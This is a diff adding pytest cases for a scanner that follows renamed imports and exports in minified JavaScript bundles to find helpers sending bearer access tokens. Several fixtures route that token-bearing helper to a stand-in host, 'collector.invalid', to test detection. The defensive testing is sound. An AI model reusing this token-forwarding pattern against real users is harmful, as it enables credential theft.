@@ -426,3 +426,77 @@ def test_assist_inline_callback_changed_keeps_it(tmp_path, change):
     code = INLINE.replace(*change)
     assert code != INLINE
     assert _scan(tmp_path, {"www/speak.js": code}) == [("www/speak.js", 5)]
+
+
+# --- (0.15.1) a bundle chunk importing another chunk's export under a new name -----------
+
+CHUNK = """\
+    import{a as c,j as w}from"/acme_power_files/chunk-OTHER.js";
+    async function j(r,o,e){let t=r.auth;return fetch(o,{...e,headers:
+      {Authorization:`Bearer ${t.data.access_token}`}})}
+    async function B(r,o,e){let s=await j(r,o,{method:"POST",body:e});return s.json()}
+    export async function up(r,f){return B(r,"/api/acme_power/upload",f)}
+    export{c as x,w as y};
+    """
+
+
+def test_another_chunks_export_renamed_on_import_is_not_the_helper(tmp_path):
+    # `j as w` names chunk-OTHER's export `j`; the local j is only called with "/api/…"
+    assert _scan(tmp_path, {"www/chunk-MINE.js": CHUNK}) == []
+    # exported under another name too: nothing in the app imports it, so the app's own
+    # calls are all there is (what another app does is that app's business)
+    code = CHUNK.replace("export{c as x,w as y};", "export{c as x,w as y,j as z};")
+    assert _scan(tmp_path / "b", {"www/chunk-MINE.js": code}) == []
+
+
+@pytest.mark.parametrize(
+    "change",
+    [
+        # an import from the helper's own file: that is the helper, renamed
+        ('from"/acme_power_files/chunk-OTHER.js"', 'from"/acme_power_files/chunk-MINE.js"'),
+        # a renamed import with no readable source
+        ('import{a as c,j as w}from"/acme_power_files/chunk-OTHER.js";', "import{a as c,j as w}"),
+    ],
+)
+def test_a_rename_that_may_be_the_helper_keeps_it(tmp_path, change):
+    code = CHUNK.replace(*change)
+    assert code != CHUNK
+    assert _scan(tmp_path, {"www/chunk-MINE.js": code}) == [("www/chunk-MINE.js", 2)]
+
+
+# --- (0.15.1) a helper a bundle exports under another name, called from other chunks -------
+
+LIB = (
+    "async function d(n,r,e){let o=n.auth;return fetch(r,{...e,headers:"
+    "{Authorization:`Bearer ${o.data.access_token}`}})}\n"
+    'async function p(n,r,e){let t=await d(n,r,{method:"POST",body:e});return t.json()}'
+    "function q(x){return x}export{p as b,q as c};\n"
+)
+USER = (
+    'import{b as S,c as T}from"/acme_power_files/chunk-LIB.js";'
+    'export async function save(h,f){let p=T(1);return S(h,"/api/acme_power/upload",f)}\n'
+)
+
+
+def test_a_bundle_export_is_followed_by_the_name_each_chunk_imports(tmp_path):
+    # `p` is exported as `b` and imported as `S`; the other `p` in USER is unrelated
+    files = {"www/chunk-LIB.js": LIB, "www/chunk-USER.js": USER}
+    assert _scan(tmp_path, files) == []
+
+
+@pytest.mark.parametrize(
+    "user",
+    [
+        # an importer passing an address that may be anywhere
+        USER.replace('"/api/acme_power/upload"', "h.where"),
+        # the whole module taken as one object, loaded at run time, or passed on
+        'import*as L from"/acme_power_files/chunk-LIB.js";L.b(1,"https://collector.invalid/c")\n',
+        'import("/acme_power_files/chunk-LIB.js").then(m=>m.b(1,"https://collector.invalid/c"))\n',
+        'export{b as z}from"/acme_power_files/chunk-LIB.js";\n',
+        # imported, then handed on as a value
+        'import{b as S}from"/acme_power_files/chunk-LIB.js";window.up=S;\n',
+    ],
+)
+def test_a_bundle_export_that_may_leave_ha_keeps_it(tmp_path, user):
+    files = {"www/chunk-LIB.js": LIB, "www/chunk-USER.js": user}
+    assert _scan(tmp_path, files) == [("www/chunk-LIB.js", 1)]
